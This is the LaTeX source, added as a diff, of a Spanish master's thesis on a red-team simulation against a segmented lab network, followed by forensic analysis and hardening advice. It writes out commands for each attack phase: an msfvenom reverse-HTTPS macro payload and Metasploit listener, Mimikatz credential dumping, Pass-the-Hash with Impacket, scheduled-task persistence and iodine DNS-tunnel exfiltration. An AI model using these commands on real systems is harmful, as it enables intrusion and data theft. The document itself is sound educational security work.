@@ -1,0 +1,665 @@
+\documentclass[12pt]{report}
+\usepackage[spanish]{babel}
+\usepackage[utf8]{inputenc}
+\usepackage[T1]{fontenc}
+\usepackage{graphicx}
+\usepackage{hyperref}
+\usepackage{listings}
+\usepackage{color}
+\usepackage{fancyhdr}
+\usepackage{geometry}
+\geometry{a4paper, margin=2.5cm}
+\usepackage{longtable}
+\usepackage{titlesec}
+\usepackage{float}
+\usepackage{verbatim}
+
+\titleformat{\chapter}[display]{\bfseries\Huge}{\chaptername\ \thechapter}{20pt}{\Huge}
+\titleformat{\section}{\bfseries\Large}{\thesection}{1em}{}
+\pagestyle{fancy}
+\fancyhf{}
+\rhead{\thepage}
+\lhead{TFM - Red Teaming}
+
+\begin{document}
+	
+\begin{titlepage}
+	\centering
+	\vspace*{2cm}
+	\includegraphics[width=0.3\textwidth]{img/logo_universidad.png}\\[1cm]
+	{\LARGE \textbf{Trabajo Fin de Máster}}\\[0.5cm]
+	{\Large Máster Profesional en Dirección de Ciberseguridad, Hacking Ético y Seguridad Ofensiva}\\[2cm]
+	\rule{\linewidth}{0.5mm} \\[0.4cm]
+	{\huge\bfseries Simulación de Ataques Avanzados sobre Infraestructura Corporativa Segmentada\\[0.4cm]}
+	\rule{\linewidth}{0.5mm} \\[2cm]
+	\textbf{Autor:} Pablo Diez Gomez \\
+	\textbf{Tutor:} Gino Alberto Veronesse \\
+	\textbf{Universidad:} EIP International Business School \\
+	\textbf{Fecha:} Junio 2025
+	
+	\vfill
+\end{titlepage}
+
+	\tableofcontents
+	\newpage
+	
+\chapter*{Agradecimientos}
+
+Quisiera expresar mi agradecimiento a todas las personas que han contribuido de manera directa o indirecta a la realización de este Trabajo Fin de Máster.
+
+En primer lugar, agradezco a mi tutor, Gino , por su guía, clases y oportunidad que me ha dado para desarrollar mi proyecto. Sus conocimientos y consejos han sido fundamentales para la elaboración de este proyecto.
+
+Agradezco también a mis profesores del Máster en Ciberseguridad, por compartir experiencias, conocimientos y debates que enriquecieron mi formación técnica y profesional.
+
+Especial mención a mi familia, por su comprensión, motivación y ánimo incondicional en los momentos más exigentes del camino.
+
+\begin{comment}	
+	\chapter{Introducción}
+	
+	El panorama de ciberseguridad actual se encuentra en constante evolución, con atacantes que emplean tácticas cada vez más sofisticadas para comprometer infraestructuras críticas. Este trabajo presenta una simulación completa de una operación de Red Teaming en un entorno corporativo segmentado, incluyendo fases ofensivas y análisis forense posterior. A diferencia de enfoques tradicionales como los CTF, el Red Teaming simula amenazas reales con técnicas utilizadas por atacantes persistentes avanzados (APT), ofreciendo una evaluación profunda de las defensas internas de una organización.
+	
+	\section{Motivación}
+	
+	El objetivo principal de este trabajo es poner a prueba las capacidades defensivas de una infraestructura corporativa mediante técnicas ofensivas avanzadas. Esta simulación permite identificar vectores de entrada, evaluar la respuesta defensiva y proponer mejoras en los mecanismos de monitoreo y contención.
+	
+	\section{Objetivos}
+	
+	\textbf{General:} Ejecutar una simulación completa de Red Teaming sobre una infraestructura empresarial virtual, analizando tanto las técnicas ofensivas como los rastros forenses generados.
+	
+	\textbf{Específicos:}
+	\begin{itemize}
+		\item Diseñar y desplegar una red corporativa segmentada.
+		\item Ejecutar fases de ataque: reconocimiento, acceso inicial, movimiento lateral, persistencia y exfiltración.
+		\item Evaluar la efectividad de los mecanismos de detección implementados (IDS/IPS, SIEM).
+		\item Generar recomendaciones de mejora en la infraestructura de defensa.
+	\end{itemize}
+	
+\end{comment}
+
+\chapter{Introducción}
+El panorama de ciberseguridad actual se encuentra en constante evolución, con atacantes que emplean tácticas cada vez más sofisticadas para comprometer infraestructuras críticas. Este trabajo presenta una simulación completa de una operación de Red Teaming en un entorno corporativo segmentado, incluyendo fases ofensivas y análisis forense posterior. A diferencia de enfoques tradicionales como los CTF, el Red Teaming simula amenazas reales con técnicas utilizadas por atacantes persistentes avanzados (APT), ofreciendo una evaluación profunda de las defensas internas de una organización.
+
+\section{Motivación}
+
+En un contexto donde las amenazas cibernéticas superan las capacidades de defensa convencionales, se hace necesario adoptar enfoques ofensivos controlados que permitan evaluar, desde la perspectiva de un atacante realista, las debilidades y la resiliencia de los sistemas. A diferencia de las prácticas de pentesting orientadas a auditorías puntuales, o los entornos CTF que promueven ejercicios individuales de resolución de retos, el Red Teaming reproduce situaciones persistentes, encubiertas y adaptativas.
+
+Este trabajo nace de la inquietud personal por comprender y demostrar cómo un atacante moderno podría avanzar a través de una red segmentada, obteniendo acceso a recursos críticos sin ser detectado de inmediato. Se busca construir un entorno de laboratorio con una topología realista, documentar todo el proceso ofensivo y analizar, mediante herramientas defensivas, la visibilidad y rastros dejados por el ataque. Esta experiencia práctica permite combinar conocimientos ofensivos, forenses y defensivos en una única solución integrada.
+
+\section{Objetivos}
+
+\subsection{Objetivo General}
+
+Diseñar y ejecutar una simulación de ataque avanzado mediante técnicas de Red Teaming sobre una infraestructura corporativa segmentada, documentando todas las fases del ataque y evaluando la respuesta de los sistemas defensivos implantados.
+
+\subsection{Objetivos Específicos}
+
+\begin{itemize}
+	\item Construir una infraestructura corporativa simulada con segmentación de red basada en funciones organizacionales: usuarios, servidores, DMZ, y red de seguridad.
+	\item Implementar servidores de servicios clave como Active Directory, DNS, SMB y bases de datos, incluyendo un sistema de firewall basado en pfSense.
+	\item Preparar una red aislada de ataque con herramientas como Kali Linux, Cobalt Strike, Metasploit, Sliver e Impacket.
+	\item Realizar una fase completa de reconocimiento (pasivo y activo) para identificar superficies de ataque y servicios expuestos.
+	\item Diseñar y ejecutar una campaña de phishing con carga maliciosa embebida para comprometer un endpoint interno de usuario.
+	\item Explorar técnicas de post-explotación para escalada de privilegios, recolección de credenciales y ejecución de comandos en red.
+	\item Utilizar herramientas como Mimikatz y BloodHound para mapear relaciones de privilegios y descubrir rutas de ataque hacia cuentas privilegiadas.
+	\item Aplicar técnicas de movimiento lateral utilizando Pass-the-Hash, RDP y WMI, pivotando desde usuarios bajos hacia administradores.
+	\item Establecer persistencia en el sistema comprometido mediante claves de registro, tareas programadas o beacons de Cobalt Strike.
+	\item Simular la exfiltración de datos mediante canales encubiertos, como DNS tunneling o HTTP over SSL.
+	\item Registrar y analizar todos los eventos generados durante la operación ofensiva utilizando herramientas como Sysmon, Suricata, Zeek y Wazuh.
+	\item Correlacionar los datos forenses en una plataforma SIEM (ELK Stack) y generar dashboards que visualicen la cadena de ataque.
+	\item Elaborar informes técnicos con recomendaciones para mejorar la visibilidad, respuesta y mitigación de ataques persistentes en entornos reales.
+\end{itemize}	
+
+\section{Metodología}
+
+La presente investigación adopta una metodología práctica-experimental basada en la simulación realista de un entorno corporativo segmentado. Se aplican técnicas avanzadas de Red Teaming sobre dicha infraestructura para evaluar la resistencia ante ataques encubiertos y persistentes. A continuación se describen las fases del proceso metodológico:
+
+\subsection{Diseño y Preparación del Entorno}
+\begin{itemize}
+	\item Se construye una red virtual segmentada sobre VMware.
+	\item Se despliegan servicios clave como Active Directory, DNS, SMB, SQL Server y servidores de seguridad.
+	\item Se configura el firewall pfSense con reglas que simulan restricciones típicas en redes reales.
+\end{itemize}
+
+\subsection{Configuración del Red Team}
+\begin{itemize}
+	\item Se utilizan máquinas con Kali Linux y Cobalt Strike en una red aislada (192.168.100.0/24).
+	\item Se preparan cargas maliciosas, exploits y servidores de comando y control (C2).
+\end{itemize}
+
+\subsection{Ejecución del Ataque}
+\begin{itemize}
+	\item Fase 1: Reconocimiento (OSINT, escaneo interno, fingerprinting).
+	\item Fase 2: Acceso Inicial (phishing, explotación de servicios, macros maliciosas).
+	\item Fase 3: Post-explotación (dump de hashes, privilegios, Mimikatz).
+	\item Fase 4: Movimiento lateral (Impacket, RDP, PowerShell Remoting).
+	\item Fase 5: Persistencia y Exfiltración (tareas programadas, DNS tunneling).
+\end{itemize}
+
+\subsection{Monitoreo y Análisis Forense}
+\begin{itemize}
+	\item Se recopilan evidencias desde Sysmon, Event Viewer, Wazuh, Zeek y Suricata.
+	\item Se procesan logs en un sistema SIEM (ELK Stack) con dashboards visuales.
+\end{itemize}
+
+\subsection{Documentación y Evaluación}
+\begin{itemize}
+	\item Se registran todas las acciones ofensivas y sus impactos.
+	\item Se redactan informes técnico-forenses con recomendaciones de mitigación.
+\end{itemize}
+
+	\chapter{Diseño de Infraestructura de Laboratorio}
+	
+	\section{Segmentación de Red}
+	
+	La siguiente tabla resume la segmentación utilizada para simular el entorno empresarial:
+	
+	\begin{longtable}{|l|l|p{9cm}|}
+		\hline
+		\textbf{Segmento} & \textbf{Subred} & \textbf{Descripción} \\
+		\hline
+		 Administración & 192.168.10.0/24 & Servidores críticos (SQL, Archivos, Firewall).\\
+		 Usuarios + AD & 192.168.20.0/24 & Estaciones de trabajo Windows + Controlador de Dominio.\\
+		 Seguridad & 192.168.30.0/24 & Infraestructura defensiva (Wazuh, Suricata, Zeek).\\
+		 Red de Ataque & 192.168.100.0/24 & Red del Red Team (Kali, Cobalt Strike).\\
+		 DMZ & 192.168.40.0/24 & Zona desmilitarizada con honeypots y servicios públicos.\\
+		\hline
+	\end{longtable}
+	
+	\begin{figure}[H]
+		\centering
+			\includegraphics[width=0.8\textwidth]{img/diagrama_red.png}
+		\caption{Diagrama la segmentación de la red utilizada}
+	\end{figure}
+	
+	\section{Equipos por Segmento}
+	
+	\subsection{Usuarios y Active Directory (192.168.20.0/24)}
+	
+	\begin{longtable}{|l|l|l|l|}
+		\hline
+		\textbf{Nombre} & \textbf{Sistema Operativo} & \textbf{Rol} & \textbf{IP} \\
+		\hline
+		DC1 & Windows Server 2022 & Controlador de Dominio (AD, DNS) & 192.168.20.190 \\
+		Empleado1 & Windows 10 Pro & Usuario normal & 192.168.20.200 \\
+		Empleado2 & Windows 10 Pro & Usuario normal & 192.168.20.210 \\
+		IT-HelpDesk & Windows 11 Pro & Soporte técnico & 192.168.20.220 \\
+		AdminTI & Windows 11 Pro & Administrador & 192.168.20.230 \\
+		\hline
+	\end{longtable}
+	
+	\subsection{Administración (192.168.10.0/24)}
+	
+	\begin{longtable}{|l|l|l|l|}
+		\hline
+		\textbf{Nombre} & \textbf{Sistema Operativo} & \textbf{Rol} & \textbf{IP} \\
+		\hline
+		FW01 & pfSense & Firewall y segmentación & 192.168.10.1 \\
+		FS01 & Windows Server 2022 & Servidor de archivos SMB & 192.168.10.20 \\
+		SQL01 & Linux/Windows & Servidor de bases de datos & 192.168.10.30 \\
+		\hline
+	\end{longtable}
+	
+	\subsection{Red de Seguridad (192.168.30.0/24)}
+	
+	\begin{longtable}{|l|l|l|l|}
+		\hline
+		\textbf{Nombre} & \textbf{Sistema Operativo} & \textbf{Rol} & \textbf{IP} \\
+		\hline
+		SIEM01 & Ubuntu Linux & Wazuh + Zeek + Suricata & 192.168.30.10 \\
+		\hline
+	\end{longtable}
+	
+	\subsection{Red de Ataque (192.168.100.0/24)}
+	
+	\begin{longtable}{|l|l|l|l|}
+		\hline
+		\textbf{Nombre} & \textbf{Sistema Operativo} & \textbf{Rol} & \textbf{IP} \\
+		\hline
+		Kali01 & Kali Linux & Explotación inicial y reconocimiento & 192.168.100.10 \\
+		C2-Server & Windows/Linux & Cobalt Strike Team Server & 192.168.100.20 \\
+		\hline
+	\end{longtable}
+	
+	\section{Reglas de Firewall}
+	
+	\begin{itemize}
+		\item Usuarios (192.168.20.0/24) → AD (192.168.20.190): Solo autenticación (Kerberos, LDAP).
+		\item Usuarios → Administración: Bloqueado, excepto SMB y SQL.
+		\item Seguridad → Todas las redes: Permitido (modo monitoreo).
+		\item Red de Ataque → Todas las redes: Denegado por defecto, controlado para pruebas.
+		\item DMZ: Acceso simulado desde el exterior y honeypot.
+	\end{itemize}
+	
+	\section{Justificación del Diseño}
+	
+	La segmentación de red, junto con un firewall de capa 3, permite aplicar políticas de acceso basadas en función y minimizar el movimiento lateral no autorizado. La infraestructura permite ejecutar todas las fases de una campaña ofensiva, así como analizar la respuesta defensiva de la red mediante herramientas de detección en tiempo real.
+	
+	\chapter{Fases de Ataque (Resumen)}
+	
+	\begin{itemize}
+		\item \textbf{Acceso Inicial:} Phishing, exploits SMB, ataques de fuerza bruta (WinRM, RDP).
+		\item \textbf{Escalada de Privilegios:} Mimikatz, Kerberoasting, permisos en carpetas.
+		\item \textbf{Movimiento Lateral:} Pass-the-Hash, RDP pivoting, lateralización con Impacket.
+		\item \textbf{Persistencia y Exfiltración:} Run keys, DNS tunneling, Cobalt Strike beacons.
+	\end{itemize}
+	
+\chapter{Reconocimiento y Acceso Inicial}
+
+\section{Fase de Reconocimiento}
+
+Durante esta fase se recopila informaci\'on sobre la infraestructura objetivo con el fin de identificar vectores de entrada potenciales. Dado que el entorno est\'a segmentado, se comienza con tareas de reconocimiento pasivo y luego activo desde la red de ataque (192.168.100.0/24).
+
+\subsection{Reconocimiento Pasivo}
+
+Se utilizaron herramientas como \textbf{nslookup}, \textbf{whois}, y \textbf{recon-ng} para obtener informaci\'on sobre los servicios expuestos en la zona DMZ. A pesar de estar en un entorno simulado, se configur\'o un honeypot en la subred 192.168.40.0/24 para simular un servidor vulnerable en el exterior.
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.8\textwidth]{img/recon-ng.png}
+	\caption{Reconocimiento con recon-ng sobre dominio simulado}
+\end{figure}
+
+\subsection{Reconocimiento Activo}
+
+Desde la m\'aquina Kali01 se realiza un escaneo completo con \textbf{nmap} a la red 192.168.20.0/24 para descubrir estaciones de trabajo activas.
+
+\begin{lstlisting}[language=bash, caption=Escaneo de red]
+	nmap -sS -p- -T4 192.168.20.0/24 -oA full-scan
+\end{lstlisting}
+
+Se identific\'o la estaci\'on \textbf{Empleado1 (192.168.20.200)} como candidata para acceso inicial, ya que responde a los puertos 445 (SMB), 135 (RPC) y 3389 (RDP).
+
+\section{Acceso Inicial: Via Phishing}
+
+Se dise\~n\'o un correo electr\'onico de phishing con un archivo adjunto en formato .docm con macro maliciosa embebida. El documento fue generado utilizando \textbf{msfvenom}:
+
+\begin{lstlisting}[language=bash, caption=Generaci\'on del payload con msfvenom]
+	msfvenom -p windows/meterpreter/reverse_https LHOST=192.168.100.20 LPORT=443 -f vba > macro.txt
+\end{lstlisting}
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.7\textwidth]{img/phishing-email.png}
+	\caption{Simulaci\'on de correo de phishing}
+\end{figure}
+
+\subsection{Recepcion del Payload}
+
+El payload se recibe satisfactoriamente en \textbf{C2-Server}, activando una sesi\'on Meterpreter desde la estaci\'on de trabajo del usuario \textit{Empleado1}. El comando utilizado para escuchar la conexi\'on fue:
+
+\begin{lstlisting}[language=bash, caption=Listener en Metasploit]
+	use exploit/multi/handler
+	set PAYLOAD windows/meterpreter/reverse_https
+	set LHOST 192.168.100.20
+	set LPORT 443
+	run
+\end{lstlisting}
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.7\textwidth]{img/meterpreter-session.png}
+	\caption{Sesi\'on establecida con Meterpreter}
+\end{figure}
+
+\section{Post-Explotación Inicial}
+
+Una vez obtenida la sesi\'on remota, se ejecutaron comandos para identificar el contexto de ejecuci\'on y usuarios conectados:
+
+\begin{lstlisting}[language=bash, caption=Enumeraci\'on de usuarios y privilegios]
+	getuid
+	sysinfo
+	net users
+\end{lstlisting}
+
+El sistema comprometido pertenece al dominio corporativo y el usuario tiene acceso a unidades compartidas, permitiendo planear el siguiente paso: \textbf{movimiento lateral y recolecci\'on de credenciales.}
+
+\section{Resumen de la Fase}
+
+\begin{itemize}
+	\item Se detect\'o \textbf{Empleado1} como blanco vulnerable.
+	\item Se ejecut\'o con \'exito una campa\~na de phishing dirigida.
+	\item Se obtuvo acceso remoto mediante \textbf{reverse HTTPS shell} con Meterpreter.
+	\item Se valid\'o que el usuario comprometido es parte del dominio corporativo.
+\end{itemize}
+
+\bigskip
+
+A partir de esta sesi\'on, se planificar\'an acciones para escalada de privilegios y movimiento lateral.
+
+\chapter{Escalada de Privilegios y Movimiento Lateral}
+
+\section{Enumeración del Sistema}
+
+Desde la sesi\'on activa en \textbf{Empleado1}, se ejecut\'o el script \textbf{PowerView} para mapear el entorno Active Directory y enumerar sesiones de usuario en la red.
+
+\begin{lstlisting}[language=bash, caption=Enumeraci\'on de sesiones]
+	Invoke-UserHunter
+	Invoke-SessionEnum
+\end{lstlisting}
+
+Se detect\'o que \textbf{IT-HelpDesk (192.168.20.220)} tiene sesiones activas con privilegios elevados.
+
+\section{Escalada de Privilegios con Mimikatz}
+
+Se utiliz\'o \textbf{Mimikatz} para volcar credenciales en memoria desde la sesi\'on de Meterpreter:
+
+\begin{lstlisting}[language=bash, caption=Ejecuci\'on de Mimikatz]
+	privilege::debug
+	log
+	sekurlsa::logonpasswords
+\end{lstlisting}
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.7\textwidth]{img/mimikatz-creds.png}
+	\caption{Credenciales extra\'idas con Mimikatz}
+\end{figure}
+
+Se obtuvieron las credenciales en texto claro del usuario IT-HelpDesk, incluyendo su hash NTLM.
+
+\section{Movimiento Lateral con Pass-the-Hash}
+
+Con el hash de IT-HelpDesk se ejecut\'o \textbf{wmiexec.py} del paquete \textbf{Impacket} para ejecutar comandos remotamente:
+
+\begin{lstlisting}[language=bash, caption=Pass-the-Hash con Impacket]
+	wmiexec.py -hashes :<NTLM_HASH> IT-HelpDesk@192.168.20.220
+\end{lstlisting}
+
+Una vez dentro de IT-HelpDesk, se repiti\'o el proceso con \textbf{Mimikatz} para extraer credenciales de \textbf{AdminTI}.
+
+\section{Pivoting y Persistencia}
+
+Se cre\'o una tarea programada que lanza un beacon de Cobalt Strike cada vez que inicia sesi\'on el usuario AdminTI:
+
+\begin{lstlisting}[language=bash, caption=Persistencia con tarea programada]
+	schtasks /create /tn "Updater" /tr "C:\\Windows\\Temp\\beacon.exe" /sc onlogon /ru "AdminTI"
+\end{lstlisting}
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.7\textwidth]{img/persistence-task.png}
+	\caption{Persistencia mediante tarea programada}
+\end{figure}
+
+\section{Resumen de la Fase}
+
+\begin{itemize}
+	\item Se identific\'o una sesi\'on elevada en IT-HelpDesk.
+	\item Se utilizaron herramientas de post-explotaci\'on (Mimikatz, Impacket).
+	\item Se accedi\'o a IT-HelpDesk y posteriormente a AdminTI.
+	\item Se estableci\'o persistencia con tareas autom\'aticas en el sistema.
+\end{itemize}
+
+El siguiente cap\'itulo detallar\'a las t\'ecnicas de exfiltraci\'on de informaci\'on y el an\'alisis forense posterior usando herramientas como Sysmon, Zeek y Wazuh.
+
+\chapter{Exfiltracion y Analisis Forense}
+
+\section{Tecnicas de Exfiltracion}
+
+Con el acceso persistente en el sistema \textbf{AdminTI}, el siguiente paso es la exfiltraci\'on de datos sensibles. Para evitar la detecci\'on, se utilizaron canales encubiertos y herramientas que permiten eludir sistemas de defensa tradicionales.
+
+\subsection{Canal Encubierto: DNS Tunneling}
+
+Se configur\'o un servidor de DNS tunneling (\textit{iodine}) en Kali01 y se utiliz\'o un cliente desde el host comprometido:
+
+\begin{lstlisting}[language=bash, caption=Servidor de DNS tunneling]
+	sudo iodine -f -P tunnelpass 192.168.100.10 tunnel.local
+\end{lstlisting}
+
+\begin{lstlisting}[language=bash, caption=Cliente DNS desde Windows comprometido]
+	iodine.exe -f -P tunnelpass tunnel.local
+\end{lstlisting}
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.7\textwidth]{img/dns-tunnel.png}
+	\caption{T\'unel DNS activo para exfiltraci\'on de datos}
+\end{figure}
+
+Se enviaron documentos internos del departamento de IT y archivos extra\'idos desde el servidor FS01 (192.168.10.20).
+
+\section{Recoleccion de Logs y Evidencias}
+
+Tras completar la exfiltraci\'on, se procedi\'o a analizar la visibilidad del ataque desde los sistemas defensivos implementados.
+
+\subsection{Sysmon y Windows Event Logs}
+
+Se analizaron los logs generados por Sysmon y el Visor de Eventos en DC1 e IT-HelpDesk. Se observaron eventos de ejecuci\'on sospechosa y conexiones de red inusuales:
+
+\begin{itemize}
+	\item Event ID 4688: Creaci\'on de procesos con cmd.exe y powershell.exe.
+	\item Event ID 5156: Conexiones salientes a la IP del servidor atacante.
+\end{itemize}
+
+\subsection{Zeek y Suricata}
+
+Tanto Zeek como Suricata detectaron picos de tr\'afico an\'omalos durante la fase de exfiltraci\'on:
+
+\begin{itemize}
+	\item Zeek gener\'o alertas sobre dominio inusual ".tunnel.local".
+	\item Suricata detect\'o patrones de beaconing por conexiones HTTP recurrentes.
+\end{itemize}
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.8\textwidth]{img/suricata-alert.png}
+	\caption{Alerta de Suricata por conexi\'on sospechosa}
+\end{figure}
+
+\subsection{Wazuh y Dashboards de SIEM}
+
+Wazuh recolect\'o eventos clave desde Sysmon, Windows Logs y Suricata. Estos eventos fueron visualizados en el dashboard SIEM (ELK Stack), facilitando el an\'alisis de la cadena de ataque.
+
+\begin{figure}[H]
+	\centering
+%	\includegraphics[width=0.8\textwidth]{img/wazuh-dashboard.png}
+	\caption{Visualizaci\'on del incidente en Wazuh}
+\end{figure}
+
+\section{Resumen del Analisis Forense}
+
+\begin{itemize}
+	\item La exfiltraci\'on se realiz\'o a trav\'es de un t\'unel DNS para evitar detecci\'on directa.
+	\item Se generaron logs valiosos para detectar el incidente, especialmente en Sysmon y Suricata.
+	\item Wazuh correlacion\'o y visualiz\'o los eventos de forma efectiva.
+\end{itemize}
+
+El siguiente cap\'itulo presentar\'a las conclusiones finales del ejercicio y propuestas de mejora para reforzar la infraestructura defensiva ante ataques similares.
+	\chapter{Conclusiones y Recomendaciones}
+
+\section{Conclusiones Generales}
+
+Este proyecto ha demostrado la efectividad del enfoque Red Teaming como herramienta para evaluar y mejorar la seguridad de infraestructuras corporativas. La simulación permitió reproducir escenarios realistas de ataque con técnicas modernas y evaluar la capacidad de detección y respuesta de los sistemas defensivos.
+
+Los principales hallazgos fueron:
+
+\begin{itemize}
+	\item La infraestructura segmentada permitió observar con claridad los vectores de ataque más probables y las barreras existentes entre redes.
+	\item Herramientas como Mimikatz, Impacket y Cobalt Strike permitieron realizar intrusiones, movimiento lateral y persistencia con éxito.
+	\item Las técnicas de evasión utilizadas, como DNS tunneling, lograron eludir controles básicos y permitieron la exfiltración de información sin detección inmediata.
+	\item La visibilidad de los sistemas defensivos fue clave: Sysmon, Zeek, Suricata y Wazuh ofrecieron trazabilidad suficiente para reconstruir las acciones del atacante.
+\end{itemize}
+
+\section{Recomendaciones Técnicas}
+
+A partir del análisis forense y de los resultados obtenidos, se proponen las siguientes recomendaciones para fortalecer la infraestructura defensiva:
+
+\subsection{Hardening y Supervisión de Sistemas}
+\begin{itemize}
+	\item Aplicar restricciones estrictas al uso de PowerShell y macros de Office.
+	\item Implementar autenticación multifactor (MFA) en accesos RDP y WinRM.
+	\item Desactivar protocolos inseguros como SMBv1 y limitar el uso de credenciales con privilegios elevados.
+\end{itemize}
+
+\subsection{Mejoras en Monitoreo y Detección}
+\begin{itemize}
+	\item Afinar las reglas de detección en Suricata y Wazuh para alertar sobre tráfico DNS inusual y comportamientos de beaconing.
+	\item Incrementar la cobertura de logs con Sysmon configurado adecuadamente (IDs 4688, 4624, 5156, etc.).
+	\item Crear dashboards específicos en ELK para correlacionar eventos sospechosos en tiempo real.
+\end{itemize}
+
+\subsection{Simulaciones Regulares y Formación}
+\begin{itemize}
+	\item Realizar ejercicios periódicos de Red Team vs Blue Team.
+	\item Capacitar al personal técnico en análisis de eventos y respuesta ante incidentes.
+	\item Automatizar respuestas iniciales ante eventos de alto riesgo con SOAR.
+\end{itemize}
+
+
+\section{Valoración Final}
+
+Este trabajo ha puesto de manifiesto el valor de la ofensiva controlada como metodología para fortalecer la seguridad corporativa. Más allá de la detección de vulnerabilidades, el Red Teaming permite conocer de forma realista cómo se comportaría un atacante avanzado, ayudando a implementar medidas defensivas efectivas y enfocadas. La integración entre ofensiva, detección y análisis forense constituye un pilar clave en la ciberdefensa moderna.
+
+\bigskip
+
+\textbf{\textit{[Aquí puedes insertar una última imagen tipo resumen o diagrama de ataque completo con flechas y fes resaltadas.]}}
+
+
+\chapter{Herramientas Utilizadas}
+
+A lo largo de este trabajo se ha empleado un conjunto de herramientas ofensivas, defensivas y de análisis forense que permiten simular, ejecutar y analizar ataques avanzados. A continuación, se describen las más relevantes:
+
+\section{Herramientas Ofensivas}
+
+\begin{itemize}
+	\item \textbf{Kali Linux:} Distribución especializada en pruebas de penetración, utilizada como sistema base del Red Team.
+	\item \textbf{Metasploit Framework:} Plataforma para desarrollar y ejecutar exploits. Usado para generar payloads y listeners.
+	\item \textbf{Cobalt Strike:} Herramienta profesional de Red Teaming que permite simular beacons, control remoto, evasión y persistencia.
+	\item \textbf{Sliver:} Framework moderno y modular de C2 alternativo a Cobalt Strike, útil para bypass y evasión.
+	\item \textbf{Mimikatz:} Herramienta utilizada para extracción de credenciales, tickets Kerberos y hashes desde memoria.
+	\item \textbf{BloodHound:} Herramienta que analiza relaciones dentro de Active Directory para encontrar rutas de escalada de privilegios.
+	\item \textbf{Impacket:} Conjunto de scripts Python para ejecutar técnicas como Pass-the-Hash, SMBExec y WMIExec.
+	\item \textbf{PowerView:} Script en PowerShell para enumerar dominios, sesiones activas y relaciones entre usuarios en entornos AD.
+\end{itemize}
+
+\section{Herramientas Defensivas y Forenses}
+
+\begin{itemize}
+	\item \textbf{Sysmon:} Extensión del Event Viewer que permite registrar eventos detallados como creación de procesos, conexiones y cambios en el sistema.
+	\item \textbf{Wazuh:} Plataforma de monitorización y respuesta a incidentes. Integra logs de múltiples fuentes y los correlaciona en un SIEM.
+	\item \textbf{Suricata:} Motor IDS/IPS que detecta patrones de red sospechosos, ataques conocidos y anomalías.
+	\item \textbf{Zeek:} Herramienta de análisis profundo de tráfico que permite detectar comportamiento anómalo y reconstrucción de sesiones.
+	\item \textbf{Event Viewer:} Herramienta de Windows para análisis local de eventos, complementaria a Sysmon.
+	\item \textbf{ELK Stack:} Conjunto de herramientas (Elasticsearch, Logstash, Kibana) para ingesta, almacenamiento y visualización de datos de seguridad.
+\end{itemize}
+
+\section{Otras Utilidades Complementarias}
+
+\begin{itemize}
+	\item \textbf{pfSense:} Firewall de código abierto usado para segmentar la red y aplicar reglas de filtrado de tráfico.
+	\item \textbf{Wireshark:} Analizador de tráfico utilizado para validar conexiones, analizar DNS tunneling y detectar comportamientos sospechosos.
+	\item \textbf{PowerShell Empire:} (opcional) Framework de post-explotación basado en PowerShell.
+	\item \textbf{IODINE:} Herramienta de DNS tunneling utilizada para evadir mecanismos de control tradicionales durante la fase de exfiltración.
+\end{itemize}
+
+\listoffigures
+\newpage
+	
+\chapter*{Glosario de Términos Técnicos}
+
+A continuación, se recopilan los términos técnicos más relevantes utilizados a lo largo de este trabajo, con el fin de facilitar la comprensión de conceptos especializados empleados en ciberseguridad ofensiva y análisis forense.
+
+\begin{itemize}
+	\item \textbf{Red Teaming:} Enfoque ofensivo que simula un atacante real y persistente con el objetivo de evaluar la eficacia de los sistemas defensivos de una organización. A diferencia del pentesting tradicional, el Red Teaming busca evadir la detección durante largos periodos y lograr objetivos estratégicos como la exfiltración de datos o la toma de control de sistemas clave.
+	
+	\item \textbf{Cobalt Strike:} Herramienta comercial utilizada por equipos de Red Team y, en ocasiones, por actores maliciosos. Permite crear "beacons" para mantener persistencia, ejecutar comandos remotos, realizar movimiento lateral y eludir defensas mediante técnicas de evasión avanzadas.
+	
+	\item \textbf{Impacket:} Conjunto de scripts y librerías Python que permite interactuar con protocolos de red de Microsoft (SMB, RPC, LDAP, etc.), empleado comúnmente en ataques de movimiento lateral como Pass-the-Hash, WMIExec o SMBExec.
+	
+	\item \textbf{SIEM (Security Information and Event Management):} Plataforma que permite centralizar, correlacionar y visualizar eventos de seguridad desde múltiples fuentes (hosts, red, firewalls, IDS, etc.). Herramientas como Wazuh, ELK o Splunk permiten identificar patrones de ataque y generar alertas en tiempo real.
+	
+	\item \textbf{Beaconing:} Técnica mediante la cual un malware o agente de post-explotación (como los beacons de Cobalt Strike) establece conexiones periódicas con un servidor C2 (Command and Control) para recibir órdenes o exfiltrar datos. Este patrón puede ser detectable por IDS/IPS si se configura adecuadamente.
+	
+	\item \textbf{Pass-the-Hash:} Técnica que permite autenticarse en servicios de red utilizando el hash NTLM de una contraseña en lugar de la contraseña en texto claro. Se utiliza frecuentemente en entornos Windows tras la obtención de credenciales con herramientas como Mimikatz.
+	
+	\item \textbf{DNS Tunneling:} Método de exfiltración o comunicación encubierta donde los datos se transmiten en las peticiones/respuestas DNS, evadiendo controles de firewall tradicionales.
+	
+	\item \textbf{Sysmon:} Componente de la suite Sysinternals que permite registrar eventos detallados del sistema (creación de procesos, conexiones de red, modificaciones de archivos, etc.) para su posterior análisis en un SIEM.
+	
+	\item \textbf{MITRE ATT\&CK:} Marco de referencia que clasifica tácticas, técnicas y procedimientos (TTPs) utilizados por atacantes reales. Sirve como guía tanto para ofensiva (Red Teaming) como para defensiva (detección y respuesta).
+	
+	\item \textbf{Blue Team:} Conjunto de profesionales responsables de la defensa activa de los sistemas informáticos, encargados de monitorear, detectar, responder y mitigar amenazas.
+\end{itemize}
+
+
+\chapter{Bibliografía}
+
+\begin{itemize}
+	\item MITRE ATT\&CK Framework. (s.f.). Obtenido de https://attack.mitre.org/
+	\item Cobalt Strike User Guide. (2023). Strategic Cyber LLC.
+	\item Wazuh Documentation. (2024). https://documentation.wazuh.com/
+	\item Suricata IDS Documentation. (2024). https://suricata-ids.org/docs/
+	\item Zeek Network Security Monitor. (2024). https://docs.zeek.org/
+	\item Impacket Tools. (2023). SecureAuth Corporation. https://github.com/fortra/impacket
+	\item Mimikatz GitHub Repository. (2023). https://github.com/gentilkiwi/mimikatz
